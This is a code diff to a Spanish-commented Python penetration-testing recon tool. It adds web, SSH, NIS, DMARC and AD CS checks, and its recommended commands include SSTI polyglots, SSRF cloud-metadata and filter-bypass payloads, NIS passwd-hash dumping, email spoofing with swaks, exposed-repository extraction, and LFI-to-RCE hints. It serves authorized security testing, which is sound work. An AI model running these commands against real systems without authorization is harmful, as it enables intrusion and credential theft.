+                hits.append({"where": "GET", "url": u, "name": p})
+    for fd in form_details or []:
+        if not isinstance(fd, dict):
+            continue
+        for p in (fd.get("parameters") or []):
+            if name_rx.match(str(p)):
+                hits.append({"where": "POST", "url": fd.get("action", ""), "name": str(p)})
+    return hits
+
+
+def _ssti_candidates(param_urls, form_details):
+    """Params con pinta de renderizarse en una plantilla → candidatos SSTI. Puro."""
+    return _params_matching(param_urls, form_details, _SSTI_PARAM_NAMES)
+
+
+def _ssrf_candidates(param_urls, form_details):
+    """Params que reciben una URL/host → candidatos SSRF. Puro."""
+    return _params_matching(param_urls, form_details, _SSRF_PARAM_NAMES)
+
+
+def _ssti_tips(hits):
+    """Polyglot de detección SSTI (solo texto, no se envía nada). Puro."""
+    if not hits:
+        return []
+    tips = ["# SSTI candidates — prueba el polyglot y mira si se EVALÚA (no inyectes payload real aún):",
+            "  polyglot: ${{<%[%'\"}}%\\.   y   {{7*7}} / ${7*7} / <%= 7*7 %> / #{7*7}  → ¿aparece 49?",
+            "  si 49 aparece: identifica el motor (tplmap -u '<url>?p=*') → Jinja2/Twig/Freemarker… → RCE"]
+    for h in hits[:5]:
+        tips.append(f"  · {h['where']} {h['name']} en {h['url'][:90]}")
+    if len(hits) > 5:
+        tips.append(f"  … y {len(hits) - 5} más")
+    return tips
+
+
+def _ssrf_tips(hits):
+    """Pruebas SSRF OOB/metadata (solo texto). Puro."""
+    if not hits:
+        return []
+    tips = ["# SSRF candidates — prueba fuera-de-banda y metadata (autorizado):",
+            "  OOB: apunta el param a http://<tu-collaborator> y mira si llega la petición",
+            "  metadata cloud: http://169.254.169.254/latest/meta-data/ (AWS) · /metadata/instance (Azure, Metadata:true)",
+            "  bypass filtro: http://127.0.0.1 → http://0177.0.0.1 / http://[::1] / http://2130706433 / dominio que resuelve a 127.0.0.1"]
+    for h in hits[:5]:
+        tips.append(f"  · {h['where']} {h['name']} en {h['url'][:90]}")
+    if len(hits) > 5:
+        tips.append(f"  … y {len(hits) - 5} más")
+    return tips
+
+
+# ── W10: DMARC (spoofability) ─────────────────────────────────────────────────────
+def _dmarc_verdict(dmarc_txt):
+    """Dado el TXT de _dmarc.<dominio> (o '' si no existe), devuelve (sev, texto) o None cuando la
+    política es estricta. p=none o ausente = el dominio es spoofeable. Puro."""
+    txt = (dmarc_txt or "").strip()
+    if not txt or "v=dmarc1" not in txt.lower():
+        return ("media", "DMARC ausente — el dominio es SPOOFEABLE (sin política anti-suplantación). "
+                        "PoC autorizada: swaks --to victima@cliente --from ceo@cliente --server <mx>")
+    m = re.search(r"\bp\s*=\s*(none|quarantine|reject)\b", txt, re.I)
+    pol = (m.group(1).lower() if m else "none")
+    if pol == "none":
+        return ("media", "DMARC p=none — monitoriza pero NO bloquea: el dominio es spoofeable en la práctica "
+                        "(swaks para PoC de phishing autorizado)")
+    if pol == "quarantine":
+        return ("info", "DMARC p=quarantine — suplantación va a spam, no se rechaza; riesgo residual de phishing")
+    return None   # p=reject → correcto, sin hallazgo
+
+
+# ── L1: auditoría de algoritmos SSH (Terrapin + débiles) ──────────────────────────
+def _ssh_algo_findings(nse_text):
+    """Analiza la salida del NSE ssh2-enum-algos (que palantir YA recolecta) y marca: Terrapin
+    (CVE-2023-48795), cifrados CBC, MACs/host-keys/KEX débiles. Devuelve lista de (sev, texto).
+    Puro — solo lee texto que ya se capturó."""
+    t = (nse_text or "").lower()
+    if not t:
+        return []
+    out = []
+    strict_kex = "kex-strict-s-v00@openssh.com" in t or "kex-strict" in t
+    chacha = "chacha20-poly1305@openssh.com" in t
+    cbc_etm = ("-cbc" in t) and ("-etm@openssh.com" in t)
+    if (chacha or cbc_etm) and not strict_kex:
+        out.append(("media", "SSH: vulnerable a Terrapin (CVE-2023-48795) — soporta "
+                            + ("ChaCha20-Poly1305" if chacha else "CBC-EtM")
+                            + " sin la contramedida strict-kex (downgrade del handshake). Verifica con 'ssh-audit <ip>'"))
+    if "-cbc" in t:
+        out.append(("info", "SSH: cifrados CBC habilitados (aes*-cbc/3des-cbc) — débiles (padding-oracle/BEAST-like); "
+                           "prioriza CTR/GCM. Detalle con 'ssh-audit <ip>'"))
+    # El token plano se ofrece aparte del "-etm@openssh.com"; un simple "(m+'-etm') not in t"
+    # se tragaba el hallazgo en cuanto existía la variante EtM (caso normal en OpenSSH moderno,
+    # que ofrece hmac-sha1 Y hmac-sha1-etm a la vez). Lookahead negativo: casa el token plano solo
+    # si NO va seguido de "-etm".
+    weak_mac = [m for m in ("hmac-md5", "hmac-sha1", "umac-64") if re.search(re.escape(m) + r"(?!-etm)", t)]
+    if weak_mac:
+        out.append(("info", f"SSH: MACs débiles ({', '.join(weak_mac)}) — colisión/longitud corta; desactívalas"))
+    weak_hostkey = [h for h in ("ssh-rsa", "ssh-dss") if h in t]
+    if weak_hostkey:
+        out.append(("info", f"SSH: host keys débiles ({', '.join(weak_hostkey)}) — SHA-1/DSA; migra a ed25519/rsa-sha2"))
+    weak_kex = [k for k in ("diffie-hellman-group1-sha1", "diffie-hellman-group-exchange-sha1",
+                            "diffie-hellman-group14-sha1") if k in t]
+    if weak_kex:
+        out.append(("info", f"SSH: KEX débil ({', '.join(weak_kex)}) — grupos pequeños/SHA-1; usa curve25519/group16+"))
+    return out
+
+
+# ── L2: NIS / ypserv sobre rpcbind ────────────────────────────────────────────────
+def _nis_from_rpcinfo(rpcinfo_text):
+    """Si la salida de rpcinfo/rpcbind anuncia NIS (ypserv/ypbind, programas 100004/100007),
+    devuelve (sev, texto); None si no. Puro."""
+    t = (rpcinfo_text or "").lower()
+    if "ypserv" in t or "ypbind" in t or "100004" in t or "100007" in t:
+        return ("media", "NIS (ypserv) expuesto vía rpcbind — si adivinas el nombre de dominio NIS, los mapas "
+                        "'passwd'/'shadow.byname' se vuelcan sin autenticar (hashes crackeables)")
+    return None
+
+
+def _nis_recon_cmds(ip):
+    """Comandos de enum NIS (solo texto). Puro."""
+    return [
+        f"rpcinfo -p {ip}   # confirma ypserv/ypbind y sus puertos",
+        f"ypwhoami {ip}   # ¿responde? necesitas el NOMBRE del dominio NIS",
+        f"domain=$(for d in $(hostname -d) corp internal lab nis local; do ypwhoami -d $d {ip} 2>/dev/null && echo $d; done)",
+        f"ypcat -d DOMINIO_NIS -h {ip} passwd   # vuelca el mapa passwd (hashes en el 2º campo → john)",
+        f"ypcat -d DOMINIO_NIS -h {ip} passwd.byname   # idem; prueba también shadow.byname / group.byname",
+    ]
+
+
+# ── G1: parseo de 'certipy find' → CA/Template reales ─────────────────────────────
+def _parse_certipy_find(out):
+    """Extrae de la salida de 'certipy find -stdout' los nombres REALES de plantillas y CAs para
+    rellenar el 'certipy req' en vez de placeholders. Devuelve {templates, cas, escs}. Puro."""
+    out = out or ""
+    def _dedup(xs):
+        seen, r = set(), []
+        for x in (s.strip() for s in xs):
+            if x and x not in seen:
+                seen.add(x)
+                r.append(x)
+        return r
+    return {
+        "templates": _dedup(re.findall(r"(?mi)^\s*Template Name\s*:\s*(.+?)\s*$", out)),
+        "cas": _dedup(re.findall(r"(?mi)^\s*CA Name\s*:\s*(.+?)\s*$", out)),
+        "escs": sorted(set(re.findall(r"ESC\d+", out))),
+    }
+
+
+# ── G3: enum AD CS por LDAP sin certipy ───────────────────────────────────────────
+def _adcs_ldap_recon_cmds(ip, user, domain):
+    """Comandos de enum de plantillas AD CS SIN certipy (ldapsearch + nxc -M adcs + msf), para
+    cuando certipy no está instalado pero hay credencial + dominio. Solo construye strings. Puro.
+    ESC1 a mano: msPKI-Certificate-Name-Flag con bit 0x1 (ENROLLEE_SUPPLIES_SUBJECT) + EKU de
+    autenticación cliente en pKIExtendedKeyUsage."""
+    conf_dn = "CN=Configuration," + ",".join(f"DC={p}" for p in (domain or "DOMINIO").split("."))
+    tmpl_dn = "CN=Certificate Templates,CN=Public Key Services,CN=Services," + conf_dn
+    return [
+        f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(user + '@' + (domain or 'DOMINIO'))} -W "
+        f"-b {shlex.quote(tmpl_dn)} '(objectClass=pKICertificateTemplate)' cn displayName "
+        "msPKI-Certificate-Name-Flag msPKI-Enrollment-Flag pKIExtendedKeyUsage msPKI-RA-Signature "
+        "nTSecurityDescriptor   # plantillas AD CS por LDAP (sin certipy) — ESC1 si Name-Flag & 0x1 + EKU auth cliente",
+        f"nxc ldap {ip} -u {shlex.quote(user)} -p PASS -M adcs   # enum de CAs/plantillas vulnerables (alternativa a certipy)",
+        f"msfconsole -q -x 'use auxiliary/gather/ldap_esc_vulnerable_cert_finder; set RHOSTS {ip}; "
+        f"set LDAPUsername {shlex.quote(user)}; set LDAPPassword PASS; run; exit'   # plantillas ESC por LDAP puro (msf)",
+    ]
 
 
 # A#20 MX-based mail-stack classifier.
@@ -6132,6 +6908,23 @@ def _ipmi_vendor_from_text(text):
             if "oracle" in key or "ilom" in key or "sun" in key:
                 return "oracle"
     return None
+
+
+def _ipmi_vendor_src(ipmi_text, services):
+    """Texto donde buscar el fabricante del BMC (A#26): la salida del NSE ipmi-version MÁS los
+    banners y productos (-sV) de TODOS los servicios — una web de administración (iDRAC/iLO/
+    Supermicro…) suele delatar el vendor aunque el propio IPMI no. `services` es la LISTA de dicts
+    de puerto que footprint_services pasa (NO un dict). Puro → testeable sin red.
+
+    (Fix: el dispatch antes hacía `(services or {}).get("banner")` tratando la lista como dict →
+    AttributeError que, bajo el except ancho de footprint_services, tiraba en SILENCIO todo el
+    footprint IPMI, incluido el hallazgo crítico 'cipher 0'.)"""
+    parts = [ipmi_text or ""]
+    for _p in services or []:
+        if isinstance(_p, dict):
+            parts.append(str(_p.get("banner", "") or ""))
+            parts.append(str(_p.get("product", "") or ""))
+    return "\n".join(parts)
 
 
 def _ipmi_vendor_tips(ip, vendor_key):
@@ -6857,14 +7650,16 @@ _NUCLEI_NO_TPL_RE = re.compile(
     r"templates directory does not exist|-update-templates")
 
 
-def _http_get(url, timeout=8, method="GET", host=None, follow=True, max_bytes=65536):
+def _http_get(url, timeout=8, method="GET", host=None, follow=True, max_bytes=65536, extra_headers=None):
     """GET/OPTIONS sin autenticar. Devuelve (status, {headers en minúscula}, cuerpo[max_bytes]).
     (None, {}, '') ante error de red/URL. Ignora el certificado TLS (labs).
     `max_bytes`: cuántos bytes del cuerpo leer (def. 64 KiB — un robots.txt o un
     security.txt largos no se truncan a mitad y pierden rutas; antes eran 4 KiB).
     `host`: fuerza la cabecera Host (para comprobar vhosts por IP sin tocar /etc/hosts).
     `follow`: si False, NO sigue redirects → devuelve el 30x con su cabecera Location
-    (urllib los sigue por defecto; sin esto no se puede ver que un 80 solo reenvía a su 443)."""
+    (urllib los sigue por defecto; sin esto no se puede ver que un 80 solo reenvía a su 443).
+    `extra_headers`: cabeceras adicionales (p.ej. Origin para probar CORS) — solo LECTURA,
+    nunca envía cuerpo ni cambia estado del objetivo."""
     import ssl
     import urllib.error
     import urllib.request
@@ -6874,6 +7669,8 @@ def _http_get(url, timeout=8, method="GET", host=None, follow=True, max_bytes=65
     headers = {"User-Agent": "palantir"}
     if host:
         headers["Host"] = host
+    if extra_headers:
+        headers.update(extra_headers)
     req = urllib.request.Request(url, method=method, headers=headers)
     _log(f"{method} {url}")
     handlers = [urllib.request.HTTPSHandler(context=ctx)]
@@ -7077,14 +7874,20 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         _step(res, f"GET {url}{path}", hit, f"HTTP {st}" + (("\n" + body[:400]) if hit else ""),
               note=f"comprobar (solo lectura) si está expuesto: {label}")
         if hit:
-            sev = "alta" if any(k in path for k in ("web.config", ".git", ".env", "elmah", "trace")) else "media"
+            sev = "alta" if any(k in path for k in ("web.config", ".git", ".env", "elmah", "trace", ".svn", ".hg")) else "media"
             _ftxt = f"Web {port}: {label} — {url}{path}"
             res["findings"].append((sev, _ftxt))
             # Comando VINCULADO al hallazgo (_attach_cmd), para que quick_wins no muestre el
-            # re-escaneo genérico '--nuclei/--crawl' como su comando (#6): .git → git-dumper (clona
-            # el repo expuesto), cualquier otro fichero sensible → curl que lo lee.
+            # re-escaneo genérico '--nuclei/--crawl' como su comando (#6): cada VCS expuesto tiene
+            # su propio volcador; cualquier otro fichero sensible → curl que lo lee.
             if ".git" in path:
                 _attach_cmd(res, _ftxt, [f"git-dumper '{url}.git/' loot_git_{port}   # descarga el repo .git expuesto → código fuente/credenciales"])
+            elif ".svn" in path:
+                _attach_cmd(res, _ftxt, [f"svn-extractor --url '{url}' --match wc.db   # reconstruye el working-copy SVN expuesto (o: wget -r -np '{url}.svn/')"])
+            elif ".hg" in path:
+                _attach_cmd(res, _ftxt, [f"wget -r -np '{url}.hg/' && (cd {target}* && hg revert --all)   # descarga y reconstruye el repo Mercurial expuesto → código fuente"])
+            elif ".DS_Store" in path:
+                _attach_cmd(res, _ftxt, [f"curl -s '{url}.DS_Store' | strings   # revela nombres de ficheros/carpetas ocultos del directorio (o: python3 -m ds_store '{url}.DS_Store')"])
             else:
                 _attach_cmd(res, _ftxt, [f"curl -sk '{url}{path}'   # lee el fichero expuesto (secretos/config)"])
 
@@ -7096,6 +7899,71 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         if hit:
             res["findings"].append(("info", f"Web {port}: {label} — {url}{path}"))
 
+    # W1 (SOLO LECTURA): ¿hay una spec OpenAPI/Swagger (o su UI) expuesta? Cada ruta es un GET; si el
+    # cuerpo casa, la spec LISTA todos los endpoints de la API → deja de fuzzear rutas a ciegas.
+    for _apath in WEB_API_DOCS:
+        _ast, _ah1, _ab = _http_get(f"{url}{_apath}")
+        if _ast == 200 and _openapi_body_hit(_ab):
+            _atxt = f"Web {port}: API doc expuesta ({_apath}) — enumera TODOS los endpoints de la API"
+            res["findings"].append(("media", _atxt))
+            _attach_cmd(res, _atxt, [
+                f"curl -s '{url}{_apath}' | jq '.paths | keys'   # lista los endpoints de la spec (read-only)",
+                f"pip install schemathesis && st run '{url}{_apath}' --checks all   # fuzz dirigido por la spec (autorizado)"])
+            break   # con una basta — todas apuntan a la misma API
+
+    # W3 (SOLO LECTURA): manda un Origin atacante a la raíz y mira si lo refleja en Access-Control-
+    # Allow-Origin (peor con Allow-Credentials:true → robo de datos autenticados cross-origin).
+    _cors_origin = "https://evil.palantir.test"
+    _cst3, _ch3, _ = _http_get(url, extra_headers={"Origin": _cors_origin})
+    _cf = _cors_finding(_cors_origin, _ch3 or {})
+    if _cf:
+        res["findings"].append(_cf)
+        if _cf[0] in ("alta", "media"):
+            # Paso CONCRETO vinculado al hallazgo (no genérico): confirma el reflejo y da la PoC.
+            _attach_cmd(res, _cf[1], [
+                f"curl -sI '{url}' -H 'Origin: {_cors_origin}' | grep -i '^access-control'   # confirma el reflejo "
+                "CORS (ACAO/Allow-Credentials); si refleja el Origin con creds → PoC fetch(url,{credentials:'include'}) cross-origin"])
+
+    # W4 (SOLO LECTURA): hash del favicon estilo Shodan (http.favicon.hash) → pivota a OTRAS IPs con
+    # el MISMO panel/producto. _http_get decodifica latin-1 (1:1 con los bytes), así que
+    # .encode('latin-1') recupera los bytes crudos exactos para el murmur3.
+    _fst, _fh4, _fbody = _http_get(f"{url}favicon.ico", max_bytes=1_000_000)
+    if _fst == 200 and _fbody:
+        try:
+            _fhash = _favicon_hash(_fbody.encode("latin-1"))
+            _ftx = f"Web {port}: favicon hash (Shodan http.favicon.hash) = {_fhash}"
+            res["findings"].append(("info", _ftx))
+            res["next"].append(
+                f"shodan search http.favicon.hash:{_fhash}   # otras IPs con el MISMO favicon (mismo producto/panel) → "
+                "pivota a más objetivos del alcance (equivalente en https://search.censys.io)")
+        except (UnicodeEncodeError, ValueError):
+            pass
+
+    # W6 (SOLO LECTURA): ¿endpoint GraphQL? Un GET a las rutas típicas; muchos devuelven 400 "Must
+    # provide query" (lo detecta _graphql_body_hit). Si existe, sugiere introspección (vuelca el esquema).
+    for _gpath in ("graphql", "api/graphql", "v1/graphql", "graphql/console", "graphiql"):
+        _gst, _gh6, _gb = _http_get(f"{url}{_gpath}")
+        # Respuestas típicas de un endpoint GraphQL a un GET: 200 (GraphiQL/IDE), 400 ("Must
+        # provide query") o 405 (solo POST). Un 404 significa que NO hay GraphQL ahí — y evita
+        # el falso positivo de un 404 JSON con "errors":[...] que _graphql_body_hit casaría.
+        if _gst in (200, 400, 405) and _graphql_body_hit(_gb):
+            _gtx = f"Web {port}: endpoint GraphQL en /{_gpath} — superficie de API no fuzzeable a ciegas"
+            res["findings"].append(("media", _gtx))
+            _gq = '{"query":"{__schema{types{name}}}"}'
+            _attach_cmd(res, _gtx, [
+                "curl -s '" + f"{url}{_gpath}" + "' -H 'Content-Type: application/json' -d '" + _gq +
+                "'   # introspección: vuelca el esquema completo (si está habilitada)",
+                f"graphw00f -t '{url}{_gpath}' -f -d   # huella del motor + detección de introspección (o: clairvoyance '{url}{_gpath}')"])
+            break
+
+    # W7 (SOLO LECTURA): ¿JWTs en el cuerpo raíz o en Set-Cookie? Decodifica solo el header y marca
+    # alg:none / HS* (crackeable offline). No valida ni falsifica nada — solo detecta y recomienda.
+    _jwt_src = (_body_root or "") + "\n" + "\n".join(str(v) for v in (hdrs_root or {}).values())
+    for _jsev, _jtxt, _jcmd in _jwt_findings(_jwt_src):
+        _jft = f"Web {port}: {_jtxt}"
+        res["findings"].append((_jsev, _jft))
+        _attach_cmd(res, _jft, [_jcmd])   # paso concreto (jwt_tool con el token real), no genérico
+
     # Los escáneres LENTOS y opt-in (nikto/nuclei/wpscan/joomscan/katana) NO corren
     # aquí — van en fp_web_slow(), llamada aparte DESPUÉS del informe preliminar (ver
     # footprint_web_slow() en run_one). Si están APAGADOS, al menos dejamos la
@@ -7106,9 +7974,9 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
     if not CRAWL:
         res["next"].append(f"palantir {ip} --crawl --resume   # crawling real con katana (enlaces/JS/formularios; opt-in, no corre por defecto)")
     cms = _detect_cms(whatweb_out)
-    if cms in ("wordpress", "joomla") and not CMS_SCAN:
-        _tool = "wpscan" if cms == "wordpress" else "joomscan"
-        res["next"].append(f"palantir {ip} --cms-scan --resume   # {cms} detectado → {_tool} (plugins/temas/usuarios/vulns; opt-in)")
+    if cms in _CMS_TOOL and not CMS_SCAN:
+        _tool = _CMS_TOOL[cms]
+        res["next"].append(f"palantir {ip} --cms-scan --resume   # {cms} detectado → {_tool} (módulos/temas/usuarios/vulns; opt-in)")
 
     # Producto reconocido por whatweb (Jenkins, Grafana, Tomcat, phpMyAdmin,
     # Webmin…) que no sea WordPress/Joomla (esos ya tienen su propia sugerencia
@@ -7220,13 +8088,15 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
             if n_items:
                 res["findings"].append(("media", f"Nikto {port}: {n_items} ítem(s) reportados (detalle completo en los pasos de esta sección)"))
             if _nikto_trace_xst(out):
-                res["findings"].append(("alta",
-                    f"Nikto {port}: método HTTP TRACE activo — vulnerable a XST (Cross-Site Tracing): "
+                _trace_f = (f"Nikto {port}: método HTTP TRACE activo — vulnerable a XST (Cross-Site Tracing): "
                     "una página con un script vulnerable a XSS en OTRO sitio puede usar TRACE para leer "
-                    "cookies HttpOnly, saltándose esa protección"))
-                res["next"].append(
+                    "cookies HttpOnly, saltándose esa protección")
+                res["findings"].append(("alta", _trace_f))
+                _trace_cmd = (
                     f"curl -X TRACE -v {url}   # confirma el método TRACE activo (nikto ya lo marcó arriba) — "
                     "deshabilítalo en la config del servidor (Apache: 'TraceEnable off')")
+                res["next"].append(_trace_cmd)
+                _attach_cmd(res, _trace_f, [_trace_cmd])
         else:
             res["missing"].append("nikto")
 
@@ -7274,7 +8144,11 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
             if summary:
                 if summary["total_vulns"]:
                     comps_s = "; ".join(f"{n} ({c} vuln)" for n, c in summary["components"][:5])
-                    res["findings"].append(("alta", f"WPScan {port}: {summary['total_vulns']} vulnerabilidad(es) conocida(s) — {comps_s}"))
+                    _wps_f = f"WPScan {port}: {summary['total_vulns']} vulnerabilidad(es) conocida(s) — {comps_s}"
+                    res["findings"].append(("alta", _wps_f))
+                    _wps_comp = summary["components"][0][0] if summary["components"] else "wordpress"
+                    _attach_cmd(res, _wps_f, [
+                        f"searchsploit {_wps_comp}   # PoC local del componente WP vulnerable que WPScan listó arriba (ajusta a la versión exacta)"])
                 if summary["users"]:
                     res["findings"].append(("media", f"WPScan {port}: usuarios enumerados — {', '.join(summary['users'][:10])}"))
         else:
@@ -7287,9 +8161,26 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                   note="JoomScan: versión/componentes/vulnerabilidades conocidas de Joomla (--cms-scan: opt-in)")
             n = len(re.findall(r"(?i)\bvulnerability\b|\bCVE-\d{4}-\d+\b", out))
             if n:
-                res["findings"].append(("alta", f"JoomScan {port}: {n} referencia(s) a vulnerabilidad en la salida (revisar detalle en los pasos)"))
+                _joom_f = f"JoomScan {port}: {n} referencia(s) a vulnerabilidad en la salida (revisar detalle en los pasos)"
+                res["findings"].append(("alta", _joom_f))
+                _attach_cmd(res, _joom_f, [
+                    f"joomscan --url {url} | tee joom.txt ; grep -iE 'CVE|vulnerab|exploit' joom.txt   # lee el detalle; luego 'searchsploit joomla <componente/versión>'"])
         else:
             res["missing"].append("joomscan")
+    elif CMS_SCAN and cms == "drupal":
+        if have("droopescan"):
+            info(f"droopescan contra {url} — puede tardar varios minutos")
+            rc, out = run_capture(["droopescan", "scan", "drupal", "-u", url], timeout=600)
+            _step(res, f"droopescan scan drupal -u {url}", rc == 0, out,
+                  note="droopescan: versión/módulos/temas de Drupal + rutas interesantes (--cms-scan: opt-in)")
+            n = len(re.findall(r"(?i)\bvulnerab|\bCVE-\d{4}-\d+\b", out))
+            if n:
+                _droop_f = f"droopescan {port}: {n} referencia(s) a vulnerabilidad en la salida (revisar detalle en los pasos)"
+                res["findings"].append(("alta", _droop_f))
+                _attach_cmd(res, _droop_f, [
+                    f"droopescan scan drupal -u {url} | tee droop.txt ; grep -iE 'CVE|vulnerab|version' droop.txt   # lee la versión/módulos; luego 'searchsploit drupal <versión>'"])
+        else:
+            res["missing"].append("droopescan")
 
     if CRAWL:
         if have("katana"):
@@ -7379,7 +8270,7 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                 # componente con versión conocida vulnerable (PRTG/CF/vsftpd/etc. detectables aquí).
                 for _hit in _banner_cves(whatweb_out):
                     res["findings"].append((_hit["severity"],
-                        f"Web {port}: {_hit['desc']} (versión detectada: {_hit['version']}) — {_hit['cve']}"))
+                        f"Web {port}: {_hit['desc']} (versión detectada: {_hit['version']}) — {_hit['cve']}{_hit['cvss']}"))
                     res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
                 # A#11 cloud-storage passivo: escanea el source HTML descargado buscando S3/Azure Blob/GCS.
                 _cloud_all = set()
@@ -7390,21 +8281,28 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                 if _cloud_all:
                     for _prov, _bk in sorted(_cloud_all):
                         _bk_disp = _bk or "?"
-                        res["findings"].append(("alta",
-                            f"Cloud storage detectado: {_prov.upper()} bucket '{_bk_disp}' referenciado en el HTML — "
-                            "revisa si es público (NoSuchBucket / listado sin auth)"))
+                        _cloud_f = (f"Cloud storage detectado: {_prov.upper()} bucket '{_bk_disp}' referenciado en el HTML — "
+                            "revisa si es público (NoSuchBucket / listado sin auth)")
+                        res["findings"].append(("alta", _cloud_f))
                         if _prov == "s3":
-                            res["next"].append(f"curl -sI https://{_bk_disp}.s3.amazonaws.com/   # bucket S3: HEAD read-only")
+                            _cl_cmd = f"curl -sI https://{_bk_disp}.s3.amazonaws.com/   # bucket S3: HEAD read-only"
                         elif _prov == "azure":
-                            res["next"].append(f"curl -s 'https://{_bk_disp}.blob.core.windows.net/?comp=list'   # Azure Blob: listar read-only")
+                            _cl_cmd = f"curl -s 'https://{_bk_disp}.blob.core.windows.net/?comp=list'   # Azure Blob: listar read-only"
                         elif _prov == "gcs":
-                            res["next"].append(f"curl -s 'https://storage.googleapis.com/{_bk_disp}?prefix='   # GCS: listar read-only")
+                            _cl_cmd = f"curl -s 'https://storage.googleapis.com/{_bk_disp}?prefix='   # GCS: listar read-only"
+                        else:
+                            _cl_cmd = ""
+                        if _cl_cmd:
+                            res["next"].append(_cl_cmd)
+                            _attach_cmd(res, _cloud_f, [_cl_cmd])
                 # A#14 upload-form bypass recommender: pasiva, flag multipart+file.
                 _up_forms = [fd for fd in crawled["form_details"] if _is_upload_form(fd)]
                 for _fd in _up_forms[:3]:
-                    res["findings"].append(("alta",
-                        f"Upload form {port}: {_fd.get('action', '?')} (multipart + campo file) — matriz de bypass en los pasos"))
-                    res["next"] += _upload_bypass_tips(_fd.get("action", url))
+                    _up_f = (f"Upload form {port}: {_fd.get('action', '?')} (multipart + campo file) — matriz de bypass en los pasos")
+                    res["findings"].append(("alta", _up_f))
+                    _up_tips = _upload_bypass_tips(_fd.get("action", url))
+                    res["next"] += _up_tips
+                    _attach_cmd(res, _up_f, _up_tips[:3])
                 # A#15 verb tampering: UN OPTIONS a la raíz + flags si GET da 401/403.
                 _opt_status, _opt_hdrs, _ = _http_get(url, method="OPTIONS")
                 _opt_allow = (_opt_hdrs or {}).get("allow", "")
@@ -7461,6 +8359,51 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                     res["findings"].append(("media",
                         f"CmdI candidates {port}: {len(_cmdi)} param(s) sospechoso(s) — {_br}"))
                     res["next"] += _cmdi_tips(_cmdi)
+                # W8 (pasivo): params con pinta de renderizarse en plantilla (SSTI) o de recibir una
+                # URL/host (SSRF). Mismo modelo que _cmdi_candidates — NO envía payloads, solo marca
+                # candidatos y deja el polyglot de detección / las pruebas OOB+metadata.
+                _ssti = _ssti_candidates(get_cands, crawled["form_details"])
+                if _ssti:
+                    _sstib = ", ".join(sorted({h["name"] for h in _ssti[:6]}))
+                    res["findings"].append(("media",
+                        f"SSTI candidates {port}: {len(_ssti)} param(s) con pinta de plantilla — {_sstib}"))
+                    res["next"] += _ssti_tips(_ssti)
+                _ssrf = _ssrf_candidates(get_cands, crawled["form_details"])
+                if _ssrf:
+                    _ssrfb = ", ".join(sorted({h["name"] for h in _ssrf[:6]}))
+                    res["findings"].append(("media",
+                        f"SSRF candidates {port}: {len(_ssrf)} param(s) que reciben URL/host — {_ssrfb}"))
+                    res["next"] += _ssrf_tips(_ssrf)
+                # W7 (crawl): JWTs hardcodeados en los bundles JS que crawleó katana (patrón típico:
+                # token de API/demo embebido). Mismo detector pasivo que fp_web_fast, ahora sobre el JS real.
+                for _jsev, _jtxt, _jcmd in _jwt_findings("\n".join(_js_bodies))[:5]:
+                    _jft = f"Web {port} (JS): {_jtxt}"
+                    res["findings"].append((_jsev, _jft))
+                    _attach_cmd(res, _jft, [_jcmd])   # paso concreto (jwt_tool con el token real), no genérico
+                # W5: parámetros OCULTOS (los que no aparecen en HTML/JS) — arjun los fuerza por diffing
+                # de respuestas, paramspider los saca de Wayback (sin tocar el objetivo). Recomendación.
+                if get_cands or crawled["forms"]:
+                    _ptgt = (get_cands[0].split("?")[0] if get_cands else url)
+                    res["next"].append(
+                        f"arjun -u '{_ptgt}'   # fuerza parámetros GET/POST ocultos por diffing → amplía la superficie (sqlmap/SSTI/IDOR)")
+                    res["next"].append(
+                        f"paramspider -d {hostname or ip}   # parámetros históricos desde archivos web (Wayback) — pasivo, no toca el objetivo")
+                # W9 (pistas pasivas): según cabeceras/stack, vectores que necesitan herramienta dedicada.
+                _rh9 = _root_hdrs or {}
+                _w9 = []
+                _cache_hdrs = [k for k in ("x-cache", "age", "cf-cache-status", "x-cache-hits") if k in _rh9]
+                if _cache_hdrs:
+                    _w9.append(f"# cache: hay caché delante ({', '.join(_cache_hdrs)}) → web-cache-vulnerability-scanner "
+                               f"-u '{url}' / Param Miner (Burp) para cache poisoning/deception")
+                if (any(k in _rh9 for k in ("via", "x-forwarded-for", "x-forwarded-host"))
+                        or "cloudflare" in str(_rh9.get("server", "")).lower()):
+                    _w9.append(f"# request smuggling: hay proxy/CDN intermedio → smuggler.py -u '{url}' / h2csmuggler "
+                               "(HTTP/2 downgrade) — autorizado y con cuidado, puede afectar a otras peticiones")
+                _ws_src = "\n".join(_js_bodies) + "\n" + "\n".join(crawled["urls"])
+                if re.search(r"wss?://|socket\.io|/websocket", _ws_src, re.I):
+                    _w9.append("# websocket: la app usa WS → revisa CSWSH (falta validación de Origin en el handshake) "
+                               "y autorización por-mensaje (wsrepl / Burp repeater WS)")
+                res["next"] += _w9
                 # --crawl ya intentó ir headless solo (ver arriba). Si NO se pudo (no había navegador, o el
                 # headless falló y caímos al estático), el crawl no ejecutó JS ni capturó XHR/fetch: en apps
                 # JS-heavy/SPA (hay formularios o NO salió ningún parámetro GET) eso deja superficie sin ver.
@@ -7486,13 +8429,15 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                     hit = _lfi_probe(url, script, param, host=hostname)
                     if hit:
                         hit_url, payload = hit
-                        res["findings"].append(("critica",
-                            f"Katana {port}: LFI CONFIRMADO en '{script}' por el parámetro '{param}' "
-                            f"(visto en un .js, no por el crawling) — {hit_url}"))
-                        res["next"].append(
+                        _lfi_f = (f"Katana {port}: LFI CONFIRMADO en '{script}' por el parámetro '{param}' "
+                            f"(visto en un .js, no por el crawling) — {hit_url}")
+                        res["findings"].append(("critica", _lfi_f))
+                        _lfi_cmd = (
                             f"curl -s '{hit_url}'   # LFI confirmado arriba — prueba wrappers PHP "
                             f"(php://filter/convert.base64-encode/resource=...) para leer fuentes, "
                             f"o log poisoning (access.log/mail/SSH) para RCE")
+                        res["next"].append(_lfi_cmd)
